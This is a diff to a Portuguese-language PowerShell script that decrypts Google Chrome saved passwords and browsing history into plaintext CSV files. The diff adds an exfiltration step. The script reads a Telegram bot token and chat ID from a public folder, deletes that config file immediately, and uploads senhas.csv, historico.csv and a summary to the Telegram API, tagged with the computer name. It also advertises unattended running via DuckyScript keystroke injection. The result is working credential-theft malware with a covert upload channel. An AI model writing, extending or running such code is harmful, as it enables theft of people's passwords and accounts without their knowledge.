@@ -13,9 +13,15 @@ próprio Chrome consegue decifrar. Por isso as senhas v20 são obtidas pela expo
 oficial do Chrome (chrome://password-manager/settings), com confirmação do Windows.
 As senhas antigas em formato v10 são decifradas diretamente pelo script (DPAPI + AES-GCM).
 
-Requer PowerShell 7+ (pwsh) e Google Chrome instalado. Nada é enviado para a rede.
+Requer PowerShell 7+ (pwsh) e Google Chrome instalado.
 O script NÃO faz nenhuma pergunta (não usa Read-Host): pode ser executado de forma não
 interativa por DuckyScript, agendador de tarefas etc.
+
+Telegram (opcional): se existir C:\Users\Public\tg.txt no formato "TOKEN CHAT_ID" (bot
+da API do Telegram), o script lê e APAGA esse arquivo no início (antes das etapas que
+podem demorar/falhar), mantém a config só em memória e, no final, envia historico.csv,
+senhas.csv e resumo.txt via sendDocument para o chat informado. Sem config válida, não
+envia nada. Por padrão (sem tg.txt) nada é enviado para a rede.
 
 Códigos de saída:
   0 = concluído (com CSV oficial, com -SenhasCsv, ou com -PularExportChrome)
@@ -97,6 +103,41 @@ Set-StrictMode -Version Latest
 $ErrorActionPreference = 'Stop'
 $ProgressPreference = 'SilentlyContinue'
 try { [Console]::OutputEncoding = [System.Text.Encoding]::UTF8 } catch { }
+
+# ---------------------------------------------------------------------------
+# Telegram (opcional): le e apaga imediatamente C:\Users\Public\tg.txt
+# A config fica apenas em memoria; o arquivo e removido antes das etapas
+# que podem demorar ou falhar. Mesmo padrao dos scripts SMB do repositorio.
+# ---------------------------------------------------------------------------
+$telegramConfigPath = 'C:\Users\Public\tg.txt'
+$telegramStatus = 'nao configurado'
+$telegramToken = $null
+$telegramChatId = $null
+if (Test-Path -LiteralPath $telegramConfigPath -PathType Leaf) {
+    $telegramConfig = $null
+    try {
+        $telegramConfig = Get-Content -LiteralPath $telegramConfigPath -Raw -ErrorAction Stop
+    }
+    catch {
+        $telegramStatus = "erro ao ler config: $($_.Exception.Message)"
+    }
+    finally {
+        Remove-Item -LiteralPath $telegramConfigPath -Force -ErrorAction SilentlyContinue
+    }
+    if ($telegramConfig) {
+        $telegramParts = @($telegramConfig.Trim() -split '\s+|\|' | Where-Object { $_ })
+        if (($telegramParts.Count -ge 2) -and
+            ($telegramParts[0] -match '^\d+:[A-Za-z0-9_-]+$') -and
+            ($telegramParts[1] -match '^-?\d+$')) {
+            $telegramToken = $telegramParts[0]
+            $telegramChatId = $telegramParts[1]
+            $telegramStatus = 'config carregada (arquivo apagado)'
+        }
+        else {
+            $telegramStatus = 'config invalida (use: TOKEN CHAT_ID)'
+        }
+    }
+}
 
 # ---------------------------------------------------------------------------
 # Acesso ao SQLite pelo winsqlite3.dll nativo do Windows (sem dependências)
@@ -524,6 +565,43 @@ function Restrict-PastaAoUsuario {
     }
 }
 
+function Send-TelegramArquivos {
+    param(
+        [string]$Token,
+        [string]$ChatId,
+        [string[]]$Arquivos,
+        [string]$LegendaPrefixo = '',
+        [string]$ApiBase = 'https://api.telegram.org'
+    )
+    $enviados = 0
+    $falhas = 0
+    $ultimoErro = ''
+    foreach ($caminho in @($Arquivos)) {
+        if (-not (Test-Path -LiteralPath $caminho -PathType Leaf)) { continue }
+        $item = Get-Item -LiteralPath $caminho
+        $legenda = $item.Name
+        if ($LegendaPrefixo) { $legenda = "$LegendaPrefixo - $($item.Name)" }
+        try {
+            $resp = Invoke-RestMethod -Uri "$($ApiBase.TrimEnd('/'))/bot$Token/sendDocument" -Method Post -Form @{
+                chat_id  = $ChatId
+                caption  = $legenda
+                document = $item
+            } -TimeoutSec 120 -ErrorAction Stop
+            if ($resp -and $resp.ok) { $enviados++ }
+            else { $falhas++; $ultimoErro = 'resposta inesperada da API' }
+        } catch {
+            $falhas++
+            $mensagem = [string]$_.Exception.Message
+            if ($Token) { $mensagem = $mensagem.Replace($Token, '***') }
+            $ultimoErro = $mensagem
+        }
+    }
+    if ($falhas -eq 0 -and $enviados -gt 0) { return 'enviado' }
+    if ($enviados -gt 0) { return "parcial ($enviados ok, $falhas falha(s): $ultimoErro)" }
+    if ($falhas -gt 0) { return "falha no envio: $ultimoErro" }
+    return 'nenhum arquivo para enviar'
+}
+
 # ---------------------------------------------------------------------------
 # Início
 # ---------------------------------------------------------------------------
@@ -720,6 +798,27 @@ try {
         Write-Warning "O Chrome deixou o CSV original em texto puro em: $caminhoCsvUsado - apague depois de conferir."
     }
     Write-Warning "senhas.csv está em texto puro. Pasta restrita ao seu usuário: $PastaSaida"
+
+    # -----------------------------------------------------------------------
+    # Telegram (opcional): envia os arquivos gerados via sendDocument
+    # A config (lida e apagada no inicio) fica apenas em memoria.
+    # -----------------------------------------------------------------------
+    if ($telegramToken -and $telegramChatId) {
+        $arquivosTelegram = @(
+            (Join-Path $PastaSaida 'historico.csv'),
+            (Join-Path $PastaSaida 'senhas.csv'),
+            (Join-Path $PastaSaida 'resumo.txt')
+        )
+        $legendaTelegram = "$env:COMPUTERNAME - export-chrome $timestamp"
+        try {
+            $telegramStatus = Send-TelegramArquivos -Token $telegramToken -ChatId $telegramChatId -Arquivos $arquivosTelegram -LegendaPrefixo $legendaTelegram
+        } catch {
+            $mensagem = [string]$_.Exception.Message
+            if ($telegramToken) { $mensagem = $mensagem.Replace($telegramToken, '***') }
+            $telegramStatus = "falha no envio: $mensagem"
+        }
+    }
+    Write-Host "Telegram: $telegramStatus"
 } finally {
     if ($tempDir -and (Test-Path -LiteralPath $tempDir)) {
         try { Remove-Item -LiteralPath $tempDir -Recurse -Force -ErrorAction Stop }
